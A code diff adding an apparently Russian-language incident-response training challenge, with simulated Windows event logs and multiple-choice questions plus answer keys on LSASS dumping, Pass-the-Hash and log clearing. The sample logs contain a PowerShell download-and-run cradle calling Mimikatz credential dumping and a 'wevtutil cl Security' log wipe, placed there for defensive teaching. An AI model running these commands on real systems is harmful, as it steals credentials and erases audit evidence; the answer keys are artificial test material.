@@ -647,8 +647,80 @@ PSPath               : Microsoft.PowerShell.Core\\Registry::HKEY_LOCAL_MACHINE\\
     bossChallenge: {
       title: 'БОСС-РЕЙД СЕКТОРА 2: Восстановление хронологии вторжения по MITRE ATT&CK',
       scenario: 'Разбор следов проникновения через фишинг, дамп памяти LSASS и горизонтальное перемещение (Pass-the-Hash).',
-      logs: '',
-      questions: [],
+      logs: `[2026-02-14 02:14:10] Microsoft-Windows-PowerShell/Operational EventID 4104 (ScriptBlock Logging):
+ScriptBlockText: IEX (New-Object Net.WebClient).DownloadString('http://10.10.14.5/payload.ps1') ; Invoke-Mimikatz -DumpCreds
+
+[2026-02-14 02:15:22] Microsoft-Windows-Sysmon/Operational EventID 10 (ProcessAccess):
+SourceImage: C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe
+TargetImage: C:\\Windows\\System32\\lsass.exe
+GrantedAccess: 0x1010 (PROCESS_VM_READ | PROCESS_QUERY_LIMITED_INFORMATION)
+CallTrace: C:\\Windows\\SYSTEM32\\ntdll.dll+9fb64|C:\\Windows\\System32\\KERNELBASE.dll+2bc8e
+
+[2026-02-14 02:16:05] Microsoft-Windows-Security-Auditing EventID 4624 (Successful Logon):
+LogonType: 3 (Network)
+AuthenticationPackage: NTLM
+AccountName: Administrator, TargetDomainName: CORP-DC
+WorkstationName: DESKTOP-ATTACKER
+KeyLength: 0, ElevatedToken: Yes (Pass-the-Hash artifact detected)
+
+[2026-02-14 02:17:40] Microsoft-Windows-Eventlog EventID 1102 (The audit log was cleared):
+SubjectUserName: Administrator
+SubjectDomainName: CORP-DC
+ProcessName: C:\\Windows\\System32\\wevtutil.exe (CommandLine: wevtutil cl Security)`,
+      questions: [
+        {
+          id: 'boss2_q1',
+          question: 'Какое событие в журнале Sysmon (Event ID 10) однозначно свидетельствует о попытке извлечения паролей и NTLM-хэшей из памяти LSASS?',
+          options: [
+            'Запуск блокнота notepad.exe с правами администратора',
+            'Обращение процесса PowerShell к памяти lsass.exe с маской прав GrantedAccess 0x1010 (PROCESS_VM_READ)',
+            'Очистка журнала событий утилитой wevtutil',
+            'Сетевой вход пользователя с типом LogonType 3'
+          ],
+          correctIndex: 1,
+          explanation: 'Sysmon Event ID 10 фиксирует межпроцессный доступ (ProcessAccess). Запрос маски 0x1010 (PROCESS_VM_READ) процессом powershell.exe к lsass.exe — прямая сигнатура выгрузки учетных записей (Mimikatz / ProcDump).',
+          topicTags: ['dfir', 'sysmon', 'lsass', 'mimikatz', 'credential-access']
+        },
+        {
+          id: 'boss2_q2',
+          question: 'Какой тип сетевого входа (Logon Type) в Security Event ID 4624 характерен для атаки Pass-the-Hash с использованием протокола NTLM?',
+          options: [
+            'Logon Type 2 (Interactive — локальный вход с клавиатуры)',
+            'Logon Type 10 (RemoteInteractive — подключение через RDP)',
+            'Logon Type 3 (Network — аутентификация по сети через SMB/RPC без ввода пароля)',
+            'Logon Type 5 (Service — запуск системной службы)'
+          ],
+          correctIndex: 2,
+          explanation: 'Атака Pass-the-Hash через Impacket/NetExec подключается к административным сетевым шарам (SMB/RPC) и регистрируется как Logon Type 3 (Network) с аутентификационным пакетом NTLM.',
+          topicTags: ['windows-auth', 'event-logs', 'pass-the-hash', 'ntlm']
+        },
+        {
+          id: 'boss2_q3',
+          question: 'Какая тактика по матрице MITRE ATT&CK соответствует зафиксированному событию Event ID 1102 ("The audit log was cleared" через wevtutil)?',
+          options: [
+            'Defense Evasion (T1070.001 - Indicator Removal on Host: Clear Windows Event Logs)',
+            'Initial Access (T1566 - Phishing)',
+            'Reconnaissance (T1595 - Active Scanning)',
+            'Credential Access (T1003 - OS Credential Dumping)'
+          ],
+          correctIndex: 0,
+          explanation: 'Очистка журналов аудита (Event ID 1102 / wevtutil cl Security) классифицируется в матрице MITRE ATT&CK как тактика Defense Evasion, техника T1070.001 (Удаление индикаторов на хосте).',
+          topicTags: ['mitre-attack', 'defense-evasion', 'anti-forensics', 'event-logs']
+        },
+        {
+          id: 'boss2_q4',
+          question: 'Какая мера защиты Active Directory и Windows полностью блокирует возможность извлечения открытых паролей и хэшей из процесса LSASS даже локальным администратором?',
+          options: [
+            'Увеличение минимальной длины пароля до 8 символов',
+            'Включение Windows Defender Credential Guard (Virtualization-Based Security / VBS) и запуск LSA в режиме RunAsPPL',
+            'Перезагрузка контроллера домена каждые 24 часа',
+            'Отключение протокола IPv6 на сетевом адаптере'
+          ],
+          correctIndex: 1,
+          explanation: 'Credential Guard изолирует процесс LSA в виртуализированной песочнице VSM (Virtual Secure Mode), защищенной гипервизором. Даже процесс с правами SYSTEM в хостовой ОС не может прочитать память изолированного LSA.',
+          topicTags: ['hardening', 'credential-guard', 'lsa-protection', 'active-directory']
+        }
+      ],
       requiredReport: true
     },
     nodes: []
